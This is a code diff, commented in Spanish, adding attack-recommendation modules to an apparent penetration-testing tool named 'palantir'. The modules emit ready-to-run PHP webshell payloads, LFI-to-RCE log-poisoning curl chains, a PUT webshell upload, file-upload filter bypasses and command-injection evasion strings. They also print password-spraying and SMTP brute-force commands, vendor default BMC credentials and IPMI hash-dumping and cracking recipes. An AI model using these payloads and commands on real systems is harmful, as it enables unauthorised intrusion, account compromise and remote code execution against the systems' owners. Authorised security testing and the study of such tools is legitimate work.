+# A#13 IDOR candidate detector + JS function-disclosure.
+# Fuente: mod 23/03/03 (sequential uid, mass enum) + 23/03/04 (CryptoJS.MD5(btoa(uid)) → reversible).
+# Clasifica params/campos sospechosos y, si hay JS crawleado, busca el builder de la referencia.
+_IDOR_PARAM_NAMES = re.compile(
+    r"^(uid|guid|uuid|id|user[_-]?id|account[_-]?id|doc[_-]?id|order[_-]?id|invoice|contract|doc|"
+    r"file|filename|download|report|ticket|session[_-]?id|oid|pid|ref)$", re.I)
+_IDOR_VALUE_SEQ_RX = re.compile(r"^\d{1,10}$")
+_IDOR_VALUE_MD5_RX = re.compile(r"^[0-9a-f]{32}$", re.I)
+_IDOR_VALUE_SHA1_RX = re.compile(r"^[0-9a-f]{40}$", re.I)
+_IDOR_VALUE_B64_RX = re.compile(r"^[A-Za-z0-9+/]{8,}={0,2}$")
+_IDOR_VALUE_HEX_RX = re.compile(r"^[0-9a-f]{6,}$", re.I)
+# Builders en JS del cliente (CryptoJS, btoa, bibliotecas comunes) que delatan el esquema →
+# una vez conocido, el valor "opaco" es derivable y la enum masiva vuelve a ser trivial.
+_JS_IDOR_BUILDERS = re.compile(
+    r"CryptoJS\.(MD5|SHA1|SHA256|AES)|\bbtoa\s*\(|\batob\s*\(|md5\s*\(|sha1\s*\(|"
+    r"\bcrypto\.subtle\.digest\b|HmacSHA\d+|Base64\.(encode|decode)", re.I)
+
+
+def _classify_idor_value(v):
+    """¿Qué forma tiene el valor? Devuelve 'seq' (entero bajo), 'md5', 'sha1', 'hex', 'b64',
+    'uuid' o None. La enum masiva depende del tipo: 'seq' → bucle for; 'md5'/'sha1'/'b64' solo
+    sirven si se encuentra el builder en JS que los genera (ver _JS_IDOR_BUILDERS). Puro."""
+    if not v or not isinstance(v, str):
+        return None
+    if _IDOR_VALUE_SEQ_RX.match(v) and len(v) <= 10:
+        return "seq"
+    if len(v) == 32 and _IDOR_VALUE_MD5_RX.match(v):
+        return "md5"
+    if len(v) == 40 and _IDOR_VALUE_SHA1_RX.match(v):
+        return "sha1"
+    if len(v) in (36, 38) and re.match(r"^\{?[0-9a-f]{8}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{12}\}?$", v, re.I):
+        return "uuid"
+    if len(v) >= 12 and _IDOR_VALUE_B64_RX.match(v):
+        return "b64"
+    if len(v) >= 6 and _IDOR_VALUE_HEX_RX.match(v):
+        return "hex"
+    return None
+
+
+def _idor_candidates(param_urls, js_bodies=None):
+    """Cruza _IDOR_PARAM_NAMES × _classify_idor_value sobre param_urls (lista de URLs con ?a=b)
+    y, opcionalmente, grepa js_bodies (lista de strings de JS crawleado) buscando builders de
+    referencia (CryptoJS.MD5, btoa…). Devuelve lista de dicts {url, param, value_type, builders}.
+    Puro (sin red). El llamante decide qué hace — mass-enum loop solo se *recomienda*, nunca se
+    corre (sería exfiltración activa, incompatible con el modo read-only de palantir)."""
+    import urllib.parse as _up
+    hits = []
+    js_blob = "\n".join(js_bodies or [])
+    builders = sorted(set(_JS_IDOR_BUILDERS.findall(js_blob))) if js_blob else []
+    for u in param_urls or []:
+        try:
+            qs = _up.parse_qs(_up.urlsplit(u).query, keep_blank_values=True)
+        except ValueError:
+            continue
+        for p, vs in qs.items():
+            if not _IDOR_PARAM_NAMES.match(p):
+                continue
+            for v in vs:
+                t = _classify_idor_value(v)
+                if not t:
+                    continue
+                hits.append({"url": u, "param": p, "value": v,
+                             "value_type": t, "builders": builders})
+    return hits
+
+
+# A#14 Upload-form bypass recommender: multipart + campo file → tabla de bypass.
+# Fuente: mod 21/03/04 (type filters) + 20/03/03 (LFI + upload). Nada se sube — solo se
+# lista la matriz de bypass para que el operador la aplique a mano o con BurpSuite.
+_UPLOAD_FIELD_RX = re.compile(r"^(file|upload|photo|avatar|image|document|attachment|img|picture)$", re.I)
+
+
+def _is_upload_form(form_detail):
+    """¿El form es multipart Y lleva al menos un campo con pinta de upload? Puro."""
+    if not isinstance(form_detail, dict):
+        return False
+    enctype = (form_detail.get("enctype") or "").lower()
+    if "multipart/form-data" not in enctype:
+        return False
+    params = form_detail.get("parameters") or []
+    return any(_UPLOAD_FIELD_RX.match(str(p)) for p in params)
+
+
+def _upload_bypass_tips(action):
+    """Matriz de bypass para un upload form: double-ext, alt-PHP, Content-Type swap, magic bytes,
+    null-byte, polyglot. Devuelve lista de strings — solo texto, nada se sube. El llamante los
+    inyecta como next-steps del hallazgo. Puro."""
+    a = action or "<accion-del-form>"
+    return [
+        f"# upload bypass (contra {a}):",
+        "  1) doble-extensión: shell.php.jpg / shell.jpg.php ; Content-Type: image/jpeg",
+        "  2) alt-PHP: .phtml / .php5 / .phar / .pht / .shtml (muchos servidores los parsean igual que .php)",
+        "  3) swap Content-Type: enviar PHP real pero con 'Content-Type: image/jpeg' en el multipart",
+        "  4) magic-bytes: prefijo 'GIF89a' + '<?php system($_GET[\"c\"]); ?>' → shell.gif que Apache ejecuta",
+        "  5) null-byte / trailing: 'shell.php%00.jpg' o 'shell.php;.jpg' (apps PHP viejas)",
+        "  6) polyglot zip/phar: shell.jpg que es a la vez una imagen y un phar → si hay LFI, incluir → RCE",
+        "  7) SVG con script embebido: XSS almacenado en apps que previsualizan SVGs",
+        "  8) si hay LFI confirmada: SUBIR cualquier cosa con PHP dentro → incluir por la LFI → RCE directo",
+    ]
+
+
+# A#15 HTTP verb-tampering (OPTIONS enum). palantir YA tiene _dangerous_methods (parse del
+# header Allow); lo que faltaba es la RECOMENDACIÓN de probar los otros verbos cuando el GET
+# devuelve 401/403 (filtro basado en método) o cuando aparecen verbos no estándar.
+_VERB_BYPASS_METHODS = ("HEAD", "POST", "PUT", "OPTIONS", "DELETE", "TRACE",
+                        "PROPFIND", "CONNECT")
+
+
+def _verb_tamper_tips(url, status, allow_header):
+    """Si el endpoint devuelve 401/403 (filtro basado en método) o anuncia verbs peligrosos,
+    devuelve una lista de pruebas de verb-tampering (HEAD/alt-verbs, GET↔POST filter).
+    Lista VACÍA si no aplica (200/OK). Puro."""
+    tips = []
+    if not url:
+        return tips
+    dm = _dangerous_methods(allow_header or "")
+    if status in (401, 403):
+        tips.append(
+            f"# verb tampering en {url} (status {status}): el filtro puede ser por VERBO, no por path/auth")
+        for m in ("HEAD", "POST", "PUT", "PATCH"):
+            tips.append(f"  curl -sIX {m} '{url}'   # ¿{m} esquiva el filtro de GET? (301/302/200 = bypass)")
+        tips.append(f"  curl -s '{url}' -X POST -d 'x=y'   # GET→POST por $_REQUEST o Apache <Limit GET>")
+    if dm:
+        tips.append(f"# métodos peligrosos activos en {url}: {', '.join(dm)}")
+        if "PUT" in dm:
+            tips.append(f"  curl -X PUT '{url}shell.jsp' --data-binary '@shell.jsp'   # ¡PUT habilitado → sube webshell!")
+        if "PROPFIND" in dm:
+            tips.append(f"  cadaver {url}   # WebDAV activo (PROPFIND) → navegar/subir con creds por defecto")
+        if "TRACE" in dm:
+            tips.append(f"  curl -X TRACE '{url}'   # Cross-Site Tracing (si hay XSS reflejado → robo de cookie HttpOnly)")
+    return tips
+
+
+# A#17 Command-injection candidate recommender.
+# Pattern-match PASIVO sobre nombres de parámetros / campos de form — nada se inyecta.
+# Nombres típicos de sinks shell + una pequeña tabla de operadores + evasión que la gente olvida
+# cuando el filtro es blacklist.
+_CMDI_PARAM_NAMES = re.compile(
+    r"^(ip|host|hostname|server|target|url|site|address|addr|domain|ping|dns|lookup|nslookup|"
+    r"cmd|command|exec|run|action|query|q|search|file|filename|path|dir|folder|include|"
+    r"redirect|next|forward|callback|jsonp|page|user|username)$", re.I)
+_CMDI_CONTEXT_WORDS = ("ping", "traceroute", "nslookup", "dig", "whois", "host-check",
+                       "network check", "diagnostic", "latency", "connectivity")
+
+
+def _cmdi_candidates(param_urls, form_details, page_source=""):
+    """Flag params con nombre que suena a sink shell + contexto de página (si el HTML de la raíz
+    menciona 'Host Checker'/'Ping tool'/'traceroute', señal más fuerte). Devuelve lista de dicts
+    {where, name, context}. Puro — NUNCA inyecta nada."""
+    import urllib.parse as _up
+    hits = []
+    low_src = (page_source or "").lower()
+    strong_context = any(w in low_src for w in _CMDI_CONTEXT_WORDS)
+    for u in param_urls or []:
+        try:
+            qs = _up.parse_qs(_up.urlsplit(u).query, keep_blank_values=True)
+        except ValueError:
+            continue
+        for p in qs:
+            if _CMDI_PARAM_NAMES.match(p):
+                hits.append({"where": "GET", "url": u, "name": p,
+                             "strong_context": strong_context})
+    for fd in form_details or []:
+        if not isinstance(fd, dict):
+            continue
+        for p in (fd.get("parameters") or []):
+            if _CMDI_PARAM_NAMES.match(str(p)):
+                hits.append({"where": "POST", "url": fd.get("action", ""), "name": p,
+                             "strong_context": strong_context})
+    return hits
+
+
+def _cmdi_tips(hits):
+    """Tabla de operadores + evasión blacklist — una sola línea por contexto, se emite una vez
+    aunque haya varios candidatos. Puro."""
+    if not hits:
+        return []
+    tips = [
+        "# cmdi candidates — NO inyectes aún; mira el handler/manpage primero:",
+        "  operadores: ;  |  &  &&  ||  $()  ``  {cmd,}  ; + URL-encoded (%3b %7c %26 %24%28%29)",
+        "  evasión blacklist: WhOaMi (case), $(rev<<<imaohw) (reversed), bash<<<$(base64 -d<<<d2hvYW1p) (b64),",
+        "    ${IFS} / %09 / <<<<<< (sin espacios), w'h'o'a'm'i (char-insertion), /???/??t (wildcards),",
+        "  Windows: ^whoami (caret escape), %programfiles:~0,1%*amd64.cmd%programfiles:~1,1% (env)",
+    ]
+    for h in hits[:5]:
+        tag = "⚠" if h.get("strong_context") else " "
+        tips.append(f"  {tag} {h['where']} {h['name']} en {h['url'][:90]}"
+                    + (" (contexto página sugiere sink shell)" if h.get("strong_context") else ""))
+    if len(hits) > 5:
+        tips.append(f"  … y {len(hits) - 5} más")
+    return tips
+
+
+# A#20 MX-based mail-stack classifier.
+# `dig MX dom +short` → clasificar self-hosted vs cloud. Un o365 descarta hydra SMTP clásico
+# y manda a o365spray/MailSniper; un self-hosted retiene la enum VRFY/RCPT + hydra.
+_MX_CLOUD_HINTS = {
+    "outlook.com": "Microsoft 365 / Exchange Online",
+    "protection.outlook.com": "Microsoft 365 / EOP",
+    "mail.protection.outlook.com": "Microsoft 365 / EOP",
+    "google.com": "Google Workspace",
+    "googlemail.com": "Google Workspace",
+    "aspmx.l.google.com": "Google Workspace (Gmail)",
+    "mimecast.com": "Mimecast (gateway)",
+    "pphosted.com": "Proofpoint (gateway)",
+    "mailgun.org": "Mailgun",
+    "sendgrid.net": "SendGrid",
+    "zoho.com": "Zoho Mail",
+    "mail.zoho.com": "Zoho Mail",
+    "messagingengine.com": "Fastmail",
+}
+
+
+def _classify_mx(mx_hosts):
+    """Dada una lista de hostnames MX, devuelve dict {kind: 'cloud'|'self-hosted'|'mixto',
+    providers: [(mx, nombre)], raw: [...]}. Cuando >=1 MX casa cloud se marca 'cloud'. Puro."""
+    if not mx_hosts:
+        return {"kind": "unknown", "providers": [], "raw": []}
+    providers = []
+    for mx in mx_hosts:
+        low = mx.lower().rstrip(".")
+        name = None
+        for suffix, pretty in _MX_CLOUD_HINTS.items():
+            if low == suffix or low.endswith("." + suffix):
+                name = pretty
+                break
+        providers.append((mx, name))
+    cloud_n = sum(1 for _, n in providers if n)
+    if cloud_n == len(providers):
+        kind = "cloud"
+    elif cloud_n == 0:
+        kind = "self-hosted"
+    else:
+        kind = "mixto"
+    return {"kind": kind, "providers": providers, "raw": list(mx_hosts)}
+
+
+def _mail_stack_tips(cls):
+    """Siguientes pasos para el stack de correo clasificado. Puro."""
+    if not cls or cls.get("kind") == "unknown":
+        return []
+    kind = cls["kind"]
+    out = []
+    if kind == "cloud":
+        prov = ", ".join(sorted({n for _, n in cls["providers"] if n}))
+        out.append(f"# mail stack: CLOUD ({prov}) — hydra SMTP/IMAP clásico suele estar capado, usa herramientas pensadas para el tenant:")
+        out.append("  o365spray --validate -d <dominio>   # valida tenant/userenum (Microsoft)")
+        out.append("  o365spray --spray -U users.txt -P passwords.txt -d <dominio> --sleep 15m   # spray con pacing")
+        out.append("  MailSniper.ps1 -Action FindOpenInboxes -ExchHostname outlook.office365.com   # post-auth")
+    elif kind == "self-hosted":
+        out.append("# mail stack: SELF-HOSTED — vía clásica VRFY/EXPN + RCPT + hydra:")
+        out.append("  smtp-user-enum -M VRFY -U users.txt -t <ip>")
+        out.append("  smtp-user-enum -M RCPT -D <dominio> -U users.txt -t <ip>   # names.txt de seclists")
+        out.append("  hydra -L users.txt -P rockyou.txt <ip> smtp  (o imap / pop3)")
+    else:
+        out.append("# mail stack: MIXTO (algún MX en cloud, otro self-hosted) — prueba ambas vías,"
+                   " priorizando los MX self-hosted (más probable que acepten hydra)")
+    return out
+
+
+# A#24 NFS nfs-ls sensitive-file + UID/GID parser.
+# El NSE `nfs-ls` imprime el CONTENIDO de los exports SIN MONTARLOS (modo listado), incluyendo
+# permisos, UID, GID y nombre. Reusamos _interesting_files (ya existente) sobre esa salida; y
+# parseamos la columna UID numérica para recomendar "crea user local con UID X y vuelve a leer".
+_NFS_LS_LINE_RX = re.compile(
+    r"^\s*(?P<perms>[-dlbcps][rwxstST\-]{9}(?:\+|@|\.)?)?\s*(?P<uid>\d+)\s+(?P<gid>\d+)\s+"
+    r"(?P<size>\d+)\s+(?P<date>(?:\S+\s+){1,3}\S+)\s+(?P<name>\S.*?)\s*$")
+_NFS_INTERESTING_UIDS = (0,)   # root, siempre interesante (si no-root-squash o si tenemos root local)
+
+
+def _parse_nfs_ls(nfs_ls_output):
+    """Extrae de la salida del NSE nfs-ls una lista de entradas {name, uid, gid, size, perms}.
+    Tolerante: líneas que no casen se ignoran (encabezados, warnings…). Puro."""
+    out = []
+    for line in (nfs_ls_output or "").splitlines():
+        m = _NFS_LS_LINE_RX.match(line)
+        if not m:
+            continue
+        try:
+            uid = int(m.group("uid"))
+            gid = int(m.group("gid"))
+            size = int(m.group("size"))
+        except (ValueError, TypeError):
+            continue
+        out.append({"name": m.group("name"), "uid": uid, "gid": gid,
+                    "size": size, "perms": m.group("perms") or ""})
+    return out
+
+
+def _nfs_sensitive_files_from_ls(nfs_ls_output):
+    """Cruza _parse_nfs_ls con _SMB_LOOT_RE (regex de ficheros sensibles ya existente para SMB:
+    id_rsa/.kdbx/web.config/…) y marca ficheros con UID==0 (root) como señal independiente.
+    Devuelve lista de entries enriquecidas con reasons=[…]. Puro."""
+    entries = _parse_nfs_ls(nfs_ls_output)
+    out = []
+    for e in entries:
+        reasons = []
+        m = _SMB_LOOT_RE.search(e["name"])
+        if m:
+            reasons.append(f"nombre sensible ({m.group(0)})")
+        if e["uid"] in _NFS_INTERESTING_UIDS:
+            reasons.append("UID=0 (root)")
+        if reasons:
+            out.append({**e, "reasons": reasons})
+    return out
+
+
+# A#25 Mail ssl-cert + capability harvester. palantir YA llama a NSE ssl-cert/pop3-capabilities/
+# imap-capabilities en fp_imap_pop3 (línea 4308), pero solo mostraba la salida cruda. Aquí la
+# parsea: CN del cert → vhost/hostname a añadir a /etc/hosts; emailAddress → identidad; caps
+# notables (LOGINDISABLED, STLS, AUTH=PLAIN sin TLS).
+_SSL_CERT_CN_RX = re.compile(r"(?mi)^(?:\s*)?(?:Subject(?:\s*Alternative\s*Name)?|SAN):?\s*(.+)$")
+_SSL_CERT_CN_FIELD_RX = re.compile(r"\bCN=([^,\s/]+)", re.I)
+_SSL_CERT_EMAIL_RX = re.compile(r"(?:emailAddress|E)=([A-Za-z0-9._%+\-]+@[A-Za-z0-9.\-]+\.[A-Za-z]{2,})", re.I)
+_SSL_CERT_SAN_DNS_RX = re.compile(r"DNS:([A-Za-z0-9._\-]+)", re.I)
+_IMAP_CAP_RX = re.compile(r"(?mi)capabilities?:\s*(.+?)$")
+# Formatos reales del script imap-capabilities/pop3-capabilities (lista separada por espacios o comas).
+
+
+def _parse_mail_ssl_cert(nse_output):
+    """Extrae del output NSE ssl-cert hostnames (CN + SAN) y emails. Devuelve
+    {hostnames: [...], emails: [...]}. Puro."""
+    txt = nse_output or ""
+    hosts = set()
+    emails = set()
+    for m in _SSL_CERT_CN_FIELD_RX.finditer(txt):
+        hosts.add(m.group(1).lower())
+    for m in _SSL_CERT_SAN_DNS_RX.finditer(txt):
+        hosts.add(m.group(1).lower())
+    for m in _SSL_CERT_EMAIL_RX.finditer(txt):
+        emails.add(m.group(1).lower())
+    return {"hostnames": sorted(h for h in hosts if "." in h),
+            "emails": sorted(emails)}
+
+
+def _parse_mail_capabilities(nse_output):
+    """Extrae de pop3-capabilities/imap-capabilities la lista de capacidades notables:
+    LOGINDISABLED, STARTTLS/STLS, AUTH=*. Devuelve dict con flags booleanos útiles. Puro."""
+    txt = (nse_output or "").upper()
+    return {"login_disabled": "LOGINDISABLED" in txt,
+            "starttls": ("STARTTLS" in txt) or ("STLS" in txt),
+            "auth_plain": "AUTH=PLAIN" in txt or "AUTH PLAIN" in txt or "AUTH-PLAIN" in txt,
+            "auth_login": "AUTH=LOGIN" in txt or "AUTH LOGIN" in txt,
+            "auth_cram_md5": "CRAM-MD5" in txt,
+            "sasl": "SASL" in txt}
+
+
+# A#26 IPMI vendor-aware default creds (mod 11/11). OUI del MAC + ipmi-version para clasificar
+# BMC y recomendar las creds correctas + receta hashcat -m 7300 (RAKP) con máscara del vendor.
+_IPMI_VENDOR_MAP = {
+    "dell": {"creds": ("root", "calvin"), "mask": "?d?u?l?s?d?u?l?s",
+             "note": "iDRAC (Dell). Pass habitual: 'calvin'. Mask 7300 rara — suelen venir pass fijas."},
+    "hp": {"creds": ("Administrator", "random-8char"), "mask": "?1?1?1?1?1?1?1?1 -1 ?d?u",
+           "note": "HP iLO. Pass por defecto = 8 chars random MAYUS+DIGIT. Mask: 8 char alfanum."},
+    "hpe": {"creds": ("Administrator", "random-8char"), "mask": "?1?1?1?1?1?1?1?1 -1 ?d?u",
+            "note": "HPE iLO (igual que HP)."},
+    "ibm": {"creds": ("USERID", "PASSW0RD"), "mask": "",
+            "note": "IBM IMM/Lenovo xClarity. Pass literal 'PASSW0RD' (cero, no O)."},
+    "lenovo": {"creds": ("USERID", "PASSW0RD"), "mask": "",
+               "note": "Lenovo xClarity / IBM IMM (mismo default)."},
+    "supermicro": {"creds": ("ADMIN", "ADMIN"), "mask": "",
+                   "note": "Supermicro BMC. Default ADMIN:ADMIN (todo mayúsculas)."},
+    "intel": {"creds": ("admin", "admin"), "mask": "",
+              "note": "Intel RMM default genérico admin:admin."},
+    "fujitsu": {"creds": ("admin", "admin"), "mask": "",
+                "note": "Fujitsu iRMC default genérico."},
+    "oracle": {"creds": ("root", "changeme"), "mask": "",
+               "note": "Oracle/Sun ILOM. Prueba root:changeme."},
+    "sun": {"creds": ("root", "changeme"), "mask": "",
+            "note": "Sun ILOM (ahora Oracle)."},
+}
+
+
+def _ipmi_vendor_from_text(text):
+    """Busca en un texto (banner MAC, ipmi-version NSE, whatweb, uname…) la pista del fabricante
+    BMC. Devuelve la clave de _IPMI_VENDOR_MAP ('dell', 'hp', 'supermicro', …) o None. Puro."""
+    if not text:
+        return None
+    low = text.lower()
+    # pistas por OUI/marca en texto crudo (prioridad: marca explícita > oui numérico)
+    for key in ("dell", "idrac", "hpe", "hewlett packard", "hewlett-packard", "iLO".lower(),
+                "supermicro", "ibm", "lenovo", "intel", "fujitsu", "irmc", "oracle", "ilom", "sun"):
+        if key in low:
+            if "dell" in key or "idrac" in key:
+                return "dell"
+            if "hp" in key or "hewlett" in key or "ilo" in key:
+                return "hp"
+            if "supermicro" in key:
+                return "supermicro"
+            if "ibm" in key or "lenovo" in key:
+                return "ibm"
+            if "intel" in key:
+                return "intel"
+            if "fujitsu" in key or "irmc" in key:
+                return "fujitsu"
+            if "oracle" in key or "ilom" in key or "sun" in key:
+                return "oracle"
+    return None
+
+
+def _ipmi_vendor_tips(ip, vendor_key):
+    """Devuelve lista de next-steps vendor-aware para un BMC identificado. Puro."""
+    if not vendor_key or vendor_key not in _IPMI_VENDOR_MAP:
+        return []
+    v = _IPMI_VENDOR_MAP[vendor_key]
+    u, p = v["creds"]
+    tips = [
+        f"# IPMI vendor: {vendor_key.upper()} — {v['note']}",
+        f"  ipmitool -I lanplus -H {ip} -U '{u}' -P '{p}' chassis status   # cred default del vendor",
+        f"  msfconsole -q -x 'use auxiliary/scanner/ipmi/ipmi_dumphashes; set RHOSTS {ip}; run'   # RAKP hash leak",
+    ]
+    if v["mask"]:
+        tips.append(f"  hashcat -m 7300 ipmi.hash -a 3 {v['mask']}   # máscara ajustada al vendor")
+    return tips
+
+
+# A#1 Safe-Spray Planner (badpwdcount-aware) — plan por usuario+ventana. palantir YA parsea la
+# lockout-policy (_parse_pass_pol) y YA hace --spray --safe; lo que faltaba era combinarlo con
+# el badpwdcount per-usuario que `nxc smb <ip> -u X -p '' --users` expone. Resultado: por cuenta,
+# "cuántos intentos quedan ANTES de bloquear" en la ventana de reset actual.
+# Formato real de `nxc ldap/smb --users --brute-forcable` / `--users` con attribute flag:
+#   "SMB  …  user1               0       <timestamp>"
+#   "LDAP …  user: svc_sql  badPwdCount: 2  badPasswordTime: 2024-03-15 14:22:00"
+_BADPWD_SMB_RX = re.compile(r"^\s*SMB\s+\S+\s+\S+\s+\S+\s+(\S+)\s+(\d+)\s+", re.M)
+_BADPWD_LDAP_RX = re.compile(r"user[:\s]+(\S+?)\b[^\n]*?badPwdCount[:\s]+(\d+)", re.I)
+
+
+def _parse_badpwd_from_users(users_output):
+    """De la salida de `nxc smb/ldap <ip> --users` extrae {username: badpwdcount} para los que
+    lo expongan. Tolerante: usuarios sin ese campo quedan fuera (merecen un pase manual). Puro."""
+    out = {}
+    for m in _BADPWD_SMB_RX.finditer(users_output or ""):
+        u, bp = m.group(1), m.group(2)
+        try:
+            out[u.lower()] = int(bp)
+        except (ValueError, TypeError):
+            continue
+    for m in _BADPWD_LDAP_RX.finditer(users_output or ""):
+        u, bp = m.group(1), m.group(2)
+        try:
+            out[u.lower()] = int(bp)
+        except (ValueError, TypeError):
+            continue
+    return out
+
+
+def _safe_spray_plan(policy, badpwd_map, users, safety_margin=1):
+    """Calcula el presupuesto de spray por usuario para no bloquear cuentas:
+    budget[u] = max(0, lockout_threshold - safety_margin - badpwd[u])
+    Si no hay lockout (None/0), budget['_unlimited']=True. Si una cuenta no aparece en el map
+    de badpwdcount, usa 0 (seguro — merece pase a mano).
+    Devuelve dict {per_user: {u: n}, total_safe: N, threshold: int|None, reset_min: str|None,
+    unlimited: bool}. Puro — NO ejecuta ningún spray."""
+    thr_s = (policy or {}).get("lockout_threshold")
+    try:
+        thr = None if thr_s in (None, "", "None", "0") else int(thr_s)
+    except (ValueError, TypeError):
+        thr = None
+    if thr is None:
+        return {"per_user": {u.lower(): -1 for u in users or []},
+                "total_safe": -1, "threshold": None,
+                "reset_min": (policy or {}).get("lockout_reset"),
+                "unlimited": True}
+    per = {}
+    for u in users or []:
+        bp = (badpwd_map or {}).get(u.lower(), 0)
+        per[u.lower()] = max(0, thr - safety_margin - bp)
+    return {"per_user": per, "total_safe": sum(per.values()),
+            "threshold": thr,
+            "reset_min": (policy or {}).get("lockout_reset"),
+            "unlimited": False}
+
+
+def _format_spray_plan(plan, pass_count=1):
+    """Resumen 1-línea del plan para mostrar antes del spray. Puro."""
+    if not plan:
+        return ""
+    if plan.get("unlimited"):
+        return (f"spray SEGURO: SIN política de bloqueo activa → spray ilimitado "
+                f"({len(plan['per_user'])} usuarios × {pass_count} pass = sin lockouts)")
+    thr = plan["threshold"]
+    n_users = len(plan["per_user"])
+    n_safe = plan["total_safe"]
+    reset = plan.get("reset_min") or "?"
+    n_blocked_near = sum(1 for v in plan["per_user"].values() if v <= 1)
+    msg = (f"spray plan: threshold={thr}, {n_users} usuarios, presupuesto SEGURO esta ventana = "
+           f"{n_safe} intentos ({n_blocked_near} cuenta(s) ya cerca del límite → saltar), "
+           f"reset cada {reset}")
+    return msg
+
+
+# A#2 LFI→RCE decision chain. Tras un LFI confirmado, ejecuta UNA extra: lee php.ini vía
+# php://filter/convert.base64-encode/resource=... Decodifica local y clasifica la rama de RCE
+# que aplica: allow_url_include → data:// ; expect loaded → expect:// ; si no, log poisoning.
+# Reusa _lfi_probe para la lectura (mismo canal). Las rutas php.ini típicas Apache/FPM/CLI.
+_PHP_INI_PATHS = [
+    "/etc/php.ini",
+    "/etc/php/8.3/apache2/php.ini", "/etc/php/8.3/fpm/php.ini", "/etc/php/8.3/cli/php.ini",
+    "/etc/php/8.2/apache2/php.ini", "/etc/php/8.2/fpm/php.ini", "/etc/php/8.2/cli/php.ini",
+    "/etc/php/8.1/apache2/php.ini", "/etc/php/8.1/fpm/php.ini",
+    "/etc/php/7.4/apache2/php.ini", "/etc/php/7.4/fpm/php.ini",
+    "/etc/php/7.3/apache2/php.ini", "/etc/php/7.0/apache2/php.ini",
+    "/usr/local/etc/php/php.ini", "/usr/local/lib/php.ini",
+    "/etc/apache2/php.ini", "/var/www/html/.htaccess",
+]
+_PHP_INI_FLAGS_RX = {
+    "allow_url_include": re.compile(r"^\s*allow_url_include\s*=\s*(On|Off|true|false|1|0)",
+                                    re.I | re.M),
+    "allow_url_fopen": re.compile(r"^\s*allow_url_fopen\s*=\s*(On|Off|true|false|1|0)",
+                                  re.I | re.M),
+    "expect_loaded": re.compile(r"^\s*extension\s*=\s*(expect(?:\.so)?)\b", re.I | re.M),
+    "disable_functions": re.compile(r"^\s*disable_functions\s*=\s*([^;\n]+)", re.I | re.M),
+}
+
+
+def _parse_php_ini_flags(ini_text):
+    """De un php.ini (ya decodificado desde base64) extrae los flags críticos para elegir la
+    rama de RCE post-LFI. Devuelve dict {allow_url_include: bool, allow_url_fopen: bool,
+    expect_loaded: bool, disable_functions: str}. Puro."""
+    on_vals = {"on", "true", "1"}
+    def _as_bool(m):
+        return bool(m and m.group(1).lower() in on_vals)
+    au_m = _PHP_INI_FLAGS_RX["allow_url_include"].search(ini_text or "")
+    af_m = _PHP_INI_FLAGS_RX["allow_url_fopen"].search(ini_text or "")
+    ex_m = _PHP_INI_FLAGS_RX["expect_loaded"].search(ini_text or "")
+    df_m = _PHP_INI_FLAGS_RX["disable_functions"].search(ini_text or "")
+    return {"allow_url_include": _as_bool(au_m),
+            "allow_url_fopen": _as_bool(af_m),
+            "expect_loaded": bool(ex_m),
+            "disable_functions": (df_m.group(1).strip() if df_m else "")}
+
+
+def _lfi_rce_plan(flags):
+    """Dado el dict de flags de php.ini, devuelve lista de next-steps RANKEADA por facilidad:
+    allow_url_include=On → data://  (RCE directa, pass la mejor);
+    expect loaded → expect://  (shell directo);
+    si no → log-poisoning (User-Agent / PHPSESSID / /proc/self/environ).
+    Puro. Lista vacía si flags is None/empty."""
+    if not flags:
+        return []
+    tips = []
+    if flags.get("allow_url_include"):
+        tips.append("# allow_url_include=On → RCE directa por data://:")
+        tips.append("  curl 'http://<ip>/?page=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjJ10pOyA/Pg==&c=id'")
+        tips.append("  # payload decodificado: <?php system($_GET['c']); ?>  (shell por ?c=cmd)")
+        tips.append("  # equivalente: php://input + POST con el PHP crudo en el body")
+    if flags.get("expect_loaded"):
+        tips.append("# extension=expect cargada → shell directo:")
+        tips.append("  curl 'http://<ip>/?page=expect://id'")
+        tips.append("  curl 'http://<ip>/?page=expect://whoami'")
+    if not flags.get("allow_url_include") and not flags.get("expect_loaded"):
+        tips.append("# allow_url_include=Off + sin expect → log poisoning (3 canales clásicos):")
+        tips.append("  1) User-Agent → log Apache/Nginx:")
+        tips.append("     curl -A '<?php system($_GET[\"c\"]); ?>' http://<ip>/ ;")
+        tips.append("     curl 'http://<ip>/?page=/var/log/apache2/access.log&c=id'")
+        tips.append("  2) PHPSESSID → /var/lib/php/sessions/sess_<id>:")
+        tips.append("     curl -b 'PHPSESSID=abc' --data-urlencode 'u=<?php system($_GET[\"c\"]); ?>' http://<ip>/ ;")
+        tips.append("     curl 'http://<ip>/?page=/var/lib/php/sessions/sess_abc&c=id'")
+        tips.append("  3) /proc/self/environ (deprecated en kernels modernos, aún funciona en algunas distros)")
+        tips.append("     curl -A '<?php system($_GET[\"c\"]); ?>' http://<ip>/?page=/proc/self/environ&c=id")
+    df = flags.get("disable_functions") or ""
+    if "system" in df.lower() or "exec" in df.lower():
+        tips.append(f"# ATENCIÓN disable_functions='{df.strip()[:80]}' → system/exec bloqueados,"
+                    " usa shell_exec/passthru/popen/proc_open o payload mail() sin -X")
+    return tips
+
+
+def _php_filter_uri_for(payload):
+    """Construye la URL-fragment 'php://filter/convert.base64-encode/resource=<path>' para leer
+    con un LFI. Usar como valor del param: '&page=php://filter/…'. Puro."""
+    return f"php://filter/convert.base64-encode/resource={payload}"
+
+
+# A#3 SNMP loot → identidades + versión→CVE.
+# Los OIDs jugosos (1.3.6.1.2.1.1.4.0 sysContact, 1.3.6.1.4.1.77.1.2.25 LanMgr users,
+# 1.3.6.1.2.1.25.6.3.1.2 installed-software con versión) ya los captura _snmp_walk_juicy. Aquí
+# los parseamos para (1) extraer emails/users → _merge_write_ad_users; (2) cada paquete+version →
+# searchsploit_one; y (3) cruzar contra _VERSION_CVES.
+_SNMP_VB_RX = re.compile(r"=\s*(?:STRING|OCTETSTR|OID|INTEGER|Counter32|Gauge32|Hex-STRING|Timeticks|IpAddress):\s*(.+)$", re.M | re.I)
+_SNMP_EMAIL_RX = re.compile(r"\b([A-Za-z0-9._%+\-]+@[A-Za-z0-9.\-]+\.[A-Za-z]{2,})\b")
+_SNMP_LANMGR_USER_RX = re.compile(r"^\s*\S*(?:lanMgr|lanmanager|userName|LanmanUser)\S*\s*=\s*STRING:\s*\"?([A-Za-z0-9._\-$]+)\"?", re.I | re.M)
